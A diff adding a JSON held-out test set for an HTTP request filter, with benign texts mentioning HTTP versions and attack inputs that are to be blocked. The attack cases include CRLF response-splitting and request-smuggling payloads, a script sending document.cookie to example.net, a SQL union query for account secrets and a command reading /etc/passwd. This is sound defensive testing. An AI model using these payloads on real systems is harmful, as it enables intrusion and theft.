@@ -1,0 +1,306 @@
+{
+ "schema_version": 1,
+ "description": "Held-out set for issue #314 (texts that mention an HTTP version). Self-authored and synthetic. Benign cases (expect=allow) are tickets, messages, settings and browser reports that name HTTP/1.1, HTTP/2 or HTTP/3. Attack cases (expect=block) split a response or a request at a line break, plain or encoded, or put another attack beside a version. Recorded on main before the fix; never tune against these cases, add new ones instead.",
+ "cases": [
+  {
+   "id": "atk-status-line",
+   "expect": "block",
+   "method": "GET",
+   "path": "/redirect?lang=en%0D%0A%0D%0AHTTP%2F1.1+200+OK%0D%0A%0D%0Aowned"
+  },
+  {
+   "id": "atk-status-line-lf",
+   "expect": "block",
+   "method": "GET",
+   "path": "/redirect?lang=en%0A%0AHTTP%2F1.0+200+OK%0A%0Aowned"
+  },
+  {
+   "id": "atk-status-line-cr",
+   "expect": "block",
+   "method": "GET",
+   "path": "/redirect?lang=en%0DHTTP%2F1.1+200+OK%0D%0Downed"
+  },
+  {
+   "id": "atk-header-then-status",
+   "expect": "block",
+   "method": "GET",
+   "path": "/redirect?lang=en%0D%0AX-Cache%3A+hit%0D%0A%0D%0AHTTP%2F1.1+302+Found%0D%0AX-Next%3A+1"
+  },
+  {
+   "id": "atk-header-after-version",
+   "expect": "block",
+   "method": "GET",
+   "path": "/fetch?path=report+HTTP%2F1.1%0D%0AX-Internal%3A+yes"
+  },
+  {
+   "id": "atk-request-truncated",
+   "expect": "block",
+   "method": "GET",
+   "path": "/fetch?path=report+HTTP%2F1.1%0D%0A%0D%0A"
+  },
+  {
+   "id": "atk-second-request",
+   "expect": "block",
+   "method": "GET",
+   "path": "/fetch?path=report+HTTP%2F1.1%0D%0AHost%3A+internal.example%0D%0A%0D%0AGET+%2Fadmin+HTTP%2F1.1"
+  },
+  {
+   "id": "atk-tab-before-status",
+   "expect": "block",
+   "method": "GET",
+   "path": "/redirect?lang=en%0D%0A%09HTTP%2F1.1+200+OK"
+  },
+  {
+   "id": "atk-encoded-break",
+   "expect": "block",
+   "method": "GET",
+   "path": "/redirect?lang=en%250d%250a+HTTP%2F1.1+200+OK"
+  },
+  {
+   "id": "atk-double-encoded-break",
+   "expect": "block",
+   "method": "GET",
+   "path": "/redirect?lang=en%25250d%25250a+HTTP%2F1.1+200+OK"
+  },
+  {
+   "id": "atk-unicode-break",
+   "expect": "block",
+   "method": "GET",
+   "path": "/redirect?lang=en%E5%98%8D%E5%98%8AHTTP%2F1.1+200+OK"
+  },
+  {
+   "id": "atk-entity-break",
+   "expect": "block",
+   "method": "GET",
+   "path": "/redirect?lang=en%26%2313%3B%26%2310%3BHTTP%2F1.1+200+OK"
+  },
+  {
+   "id": "atk-escaped-break",
+   "expect": "block",
+   "method": "POST",
+   "path": "/api/v1/hooks",
+   "headers": {
+    "Content-Type": "application/json"
+   },
+   "body_json": {
+    "name": "en\\r\\n HTTP/1.1 200 OK"
+   }
+  },
+  {
+   "id": "atk-document-body",
+   "expect": "block",
+   "method": "GET",
+   "path": "/redirect?lang=en%0D%0A%0D%0A%3Chtml%3EHTTP%2F1.1%3C%2Fhtml%3E"
+  },
+  {
+   "id": "atk-json-status-line",
+   "expect": "block",
+   "method": "POST",
+   "path": "/api/v1/hooks",
+   "headers": {
+    "Content-Type": "application/json"
+   },
+   "body_json": {
+    "name": "x\r\nHTTP/1.1 200 OK\r\n\r\nowned"
+   }
+  },
+  {
+   "id": "atk-form-cookie",
+   "expect": "block",
+   "method": "POST",
+   "path": "/profile",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "name=x+HTTP%2F1.1%0D%0ASet-Cookie%3A+session%3D1"
+  },
+  {
+   "id": "atk-beside-script",
+   "expect": "block",
+   "method": "POST",
+   "path": "/tickets",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "text=HTTP%2F2+%3Cscript%3Efetch%28%22%2F%2Fexample.net%2F%22%2Bdocument.cookie%29%3C%2Fscript%3E"
+  },
+  {
+   "id": "atk-beside-union",
+   "expect": "block",
+   "method": "POST",
+   "path": "/tickets",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "text=HTTP%2F2%27+union+select+login%2C+secret+from+accounts+--+"
+  },
+  {
+   "id": "atk-beside-command",
+   "expect": "block",
+   "method": "POST",
+   "path": "/tickets",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "text=HTTP%2F2%3B+cat+%2Fetc%2Fpasswd"
+  },
+  {
+   "id": "atk-other-field",
+   "expect": "block",
+   "method": "POST",
+   "path": "/tickets",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "title=HTTP%2F2+question&text=x%0D%0AHTTP%2F1.1+200+OK"
+  },
+  {
+   "id": "atk-field-name",
+   "expect": "block",
+   "method": "POST",
+   "path": "/profile",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "x%0D%0AHTTP%2F1.1+200+OK=1"
+  },
+  {
+   "id": "ben-network-error-report",
+   "expect": "allow",
+   "method": "POST",
+   "path": "/reports",
+   "headers": {
+    "Content-Type": "application/reports+json"
+   },
+   "body": "[{\"age\": 12, \"type\": \"network-error\", \"url\": \"https://www.example.com/style.css\", \"user_agent\": \"Mozilla/5.0\", \"body\": {\"elapsed_time\": 80, \"method\": \"GET\", \"phase\": \"application\", \"protocol\": \"http/1.1\", \"referrer\": \"https://www.example.com/\", \"sampling_fraction\": 0.5, \"server_ip\": \"203.0.113.20\", \"status_code\": 503, \"type\": \"http.error\"}}]"
+  },
+  {
+   "id": "ben-resource-timing",
+   "expect": "allow",
+   "method": "POST",
+   "path": "/rum/collect",
+   "headers": {
+    "Content-Type": "application/json"
+   },
+   "body_json": {
+    "page": "/shop",
+    "resources": [
+     {
+      "name": "app.js",
+      "nextHopProtocol": "http/1.1",
+      "duration": 31.2
+     },
+     {
+      "name": "logo.png",
+      "nextHopProtocol": "h2",
+      "duration": 12.5
+     }
+    ]
+   }
+  },
+  {
+   "id": "ben-release-note",
+   "expect": "allow",
+   "method": "POST",
+   "path": "/admin/news",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "title=New+in+version+4&body=Our+servers+now+speak+HTTP%2F2+and+HTTP%2F3."
+  },
+  {
+   "id": "ben-ticket",
+   "expect": "allow",
+   "method": "POST",
+   "path": "/support/tickets",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "subject=Slow+downloads&message=Hello%2C%0D%0A%0D%0Asince+the+update+our+client+falls+back+to+HTTP%2F1.1+and+downloads+are+slow.%0D%0ACan+you+help%3F%0D%0A%0D%0AThanks%2C+Dana"
+  },
+  {
+   "id": "ben-chat",
+   "expect": "allow",
+   "method": "POST",
+   "path": "/api/v1/messages",
+   "headers": {
+    "Content-Type": "application/json"
+   },
+   "body_json": {
+    "text": "Does the load balancer support HTTP/2?"
+   }
+  },
+  {
+   "id": "ben-search",
+   "expect": "allow",
+   "method": "GET",
+   "path": "/search?q=http%2F2+push+deprecated"
+  },
+  {
+   "id": "ben-config",
+   "expect": "allow",
+   "method": "POST",
+   "path": "/api/v1/probes",
+   "headers": {
+    "Content-Type": "application/json"
+   },
+   "body_json": {
+    "name": "shop",
+    "protocol": "HTTP/1.1",
+    "interval": 30
+   }
+  },
+  {
+   "id": "ben-commit-message",
+   "expect": "allow",
+   "method": "POST",
+   "path": "/api/v1/commits",
+   "headers": {
+    "Content-Type": "application/json"
+   },
+   "body_json": {
+    "message": "Enable HTTP/2 for the image host\n\nClients without support keep using HTTP/1.1, as before."
+   }
+  },
+  {
+   "id": "ben-german",
+   "expect": "allow",
+   "method": "POST",
+   "path": "/forum/reply",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "text=Der+Proxy+versteht+nur+HTTP%2F1.0%2C+deshalb+geht+Keep-Alive+nicht."
+  },
+  {
+   "id": "ben-job-advert",
+   "expect": "allow",
+   "method": "POST",
+   "path": "/hr/jobs/new",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "text=You+know+TCP%2C+TLS+and+HTTP%2F1.1+well.%0A-+five+years+of+experience%0A-+good+English"
+  },
+  {
+   "id": "ben-line-ends-with-version",
+   "expect": "allow",
+   "method": "POST",
+   "path": "/forum/reply",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "text=We+have+switched+to+HTTP%2F3%0Aand+it+works+well."
+  },
+  {
+   "id": "ben-ticket-with-labels",
+   "expect": "allow",
+   "method": "POST",
+   "path": "/support/tickets",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "message=Browser%3A+Firefox+140%0D%0AProtocol%3A+HTTP%2F2%0D%0AProblem%3A+page+stays+empty"
+  }
+ ]
+}
